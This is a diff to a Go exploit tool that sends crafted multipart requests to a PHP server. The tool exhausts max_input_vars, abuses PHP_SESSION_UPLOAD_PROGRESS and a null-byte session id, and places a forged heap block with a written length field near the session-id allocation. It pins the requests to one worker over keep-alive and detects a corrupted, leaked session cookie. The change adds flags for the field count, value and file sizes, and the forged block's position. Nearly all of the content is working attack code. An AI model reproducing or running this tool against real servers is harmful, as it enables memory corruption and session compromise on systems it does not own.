@@ -44,6 +44,11 @@ type config struct {
 	verbose  bool
 	hex      bool
 	bcount   int
+	flen     int
+	afields  int
+	aval     int
+	afile    int
+	forgepos int
 	ncookies int
 	cookielen int
 	gCount   int
@@ -72,14 +77,14 @@ func buildMultipart(parts []part, boundary string) string {
 // fields to exhaust max_input_vars, the session fields, a file part and one
 // oversized field that pushes the worker over memory_limit.
 func buildA(c config) string {
-	parts := make([]part, 0, 1006)
-	for i := 0; i < 1001; i++ {
-		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte("x")})
+	parts := make([]part, 0, c.afields+4)
+	for i := 0; i < c.afields; i++ {
+		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte(strings.Repeat("x", c.aval))})
 	}
 	parts = append(parts,
 		part{name: "PHPSESSID", data: []byte("\x00")},
 		part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
-		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", 64))},
+		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
 		part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
 	)
 	return buildMultipart(parts, strings.Repeat("S", 17))
@@ -93,41 +98,61 @@ func buildB(c config) string {
 		{name: "PHPSESSID", data: []byte(c.sid)},
 		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
 	}
-	for j := 0; j < c.stage1N; j++ {
-		v := fmt.Sprintf("v%04d", j) + strings.Repeat("x", 44)
-		if len(v) > 48 {
-			v = v[:48]
-		}
-		parts = append(parts, part{name: fmt.Sprintf("%d", 1000+j), data: []byte(v)})
-	}
 	forge := []byte(strings.Repeat("A", c.forgeLen79))
 	binary.LittleEndian.PutUint64(forge[c.forgeOff:c.forgeOff+8], c.forgeLen)
 	if len(forge) > 0x18 {
 		forge[0x18] = 'L'
 	}
-	parts = append(parts, part{name: fmt.Sprintf("%d", c.forgeAt), data: forge})
+	forgePart := part{name: fmt.Sprintf("%d", c.forgeAt), data: forge}
+	// -forgepos places the forged block among the fillers instead of at the
+	// end, which moves it relative to the session id allocation.
+	inserted := false
+	for j := 0; j < c.stage1N; j++ {
+		if c.forgepos == j {
+			parts = append(parts, forgePart)
+			inserted = true
+		}
+		v := fmt.Sprintf("v%04d", j) + strings.Repeat("x", c.flen)
+		if len(v) > c.flen {
+			v = v[:c.flen]
+		}
+		parts = append(parts, part{name: fmt.Sprintf("%d", 1000+j), data: []byte(v)})
+	}
+	if !inserted {
+		parts = append(parts, forgePart)
+	}
 	return buildMultipart(parts, strings.Repeat("B", 10))
 }
 
-// kaPair sends A and B over one connection, which pins both to the same
-// worker when the instance fronts several with round-robin.
-func kaPair(c config) (string, string, error) {
+// kaPair sends A and then c.bcount B's over one connection, which pins them
+// all to the same worker when the instance fronts several with round-robin.
+// It returns the first B whose session cookie is not a plain fresh id.
+func kaPair(c config) (string, string, int, error) {
 	conn, err := dialC(c)
 	if err != nil {
-		return "", "", err
+		return "", "", 0, err
 	}
 	defer conn.Close()
 	rw := bufio.NewReadWriter(bufio.NewReader(conn), bufio.NewWriter(conn))
 	aResp, err := sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
 	if err != nil {
-		return "", "", fmt.Errorf("A: %w", err)
+		return "", "", 0, fmt.Errorf("A: %w", err)
 	}
-	time.Sleep(200 * time.Millisecond)
-	bResp, err := sendReq(c, conn, rw, buildB(c), strings.Repeat("B", 10), extraCookies(c), true)
-	if err != nil {
-		return aResp, "", fmt.Errorf("B: %w", err)
+	last := ""
+	for k := 1; k <= c.bcount; k++ {
+		time.Sleep(200 * time.Millisecond)
+		bc := c
+		bc.query = makeQuery(c)
+		bResp, err := sendReq(bc, conn, rw, buildB(bc), strings.Repeat("B", 10), extraCookies(bc), true)
+		if err != nil {
+			return aResp, last, k, fmt.Errorf("B%d: %w", k, err)
+		}
+		last = bResp
+		if cj := cookie(bResp); cj != "" && len(cj) != 32 && len(cj) != len(c.sid) {
+			return aResp, bResp, k, nil
+		}
 	}
-	return aResp, bResp, nil
+	return aResp, last, c.bcount, nil
 }
 
 func sendReq(c config, conn net.Conn, rw *bufio.ReadWriter, body, boundary, cookie string, keepalive bool) (string, error) {
@@ -272,6 +297,11 @@ func main() {
 	flag.IntVar(&c.gCount, "gcount", 0, "GET fields to send on B (parsed before POST)")
 	flag.IntVar(&c.gLen, "glen", 32, "length of each GET field value on B")
 	flag.IntVar(&c.bcount, "bcount", 1, "B requests to send after each A")
+	flag.IntVar(&c.flen, "flen", 48, "filler value length in B")
+	flag.IntVar(&c.afields, "afields", 1001, "number of pNNNN fields in A")
+	flag.IntVar(&c.aval, "aval", 1, "A field value length")
+	flag.IntVar(&c.afile, "afile", 64, "A uploaded file part size")
+	flag.IntVar(&c.forgepos, "forgepos", -1, "insert the forged part before filler k instead of last")
 	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
 	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
 	flag.Parse()
@@ -286,9 +316,9 @@ func main() {
 		if *ka {
 			bc := c
 			bc.query = makeQuery(c)
-			aResp, resp, err := kaPair(bc)
+			aResp, resp, idx, err := kaPair(bc)
 			if err != nil {
-				fmt.Printf("attempt %d ka: %v\n", attempt, err)
+				fmt.Printf("attempt %d ka(b%d): %v\n", attempt, idx, err)
 				continue
 			}
 			if c.dumpA != "" {
@@ -299,8 +329,8 @@ func main() {
 			}
 			cj := cookie(resp)
 			status := strings.SplitN(resp, "\r\n", 2)[0]
-			fmt.Printf("attempt %d ka: %s bytes=%d cookie=%d decoded=%d\n",
-				attempt, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
+			fmt.Printf("attempt %d ka/b%d: %s bytes=%d cookie=%d decoded=%d\n",
+				attempt, idx, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
 			if len(cj) != 32 && len(cj) != len(c.sid) && cj != "" {
 				if c.verbose {
 					fmt.Printf("cookie: %s\n", cj)
